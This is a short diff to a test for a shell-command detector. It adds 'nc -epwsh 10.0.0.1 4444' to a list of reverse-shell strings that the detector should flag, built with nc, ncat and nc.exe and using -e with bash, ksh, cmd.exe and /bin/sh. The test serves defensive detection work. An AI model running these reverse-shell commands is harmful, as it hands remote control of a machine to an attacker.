@@ -535,6 +535,7 @@ async def test_destructive_shell_detected(text: str, patch_central_database):
         "nc 10.0.0.1 4444 -ebash",
         "ncat -cbash 10.0.0.1 4444",
         "nc -eksh 10.0.0.1 4444",
+        "nc -epwsh 10.0.0.1 4444",
         "nc.exe -ecmd.exe 10.0.0.1 4444",
         # A backslash at the end of a line continues the command.
         "nc -lvnp 4444 \\\n  -e /bin/sh",
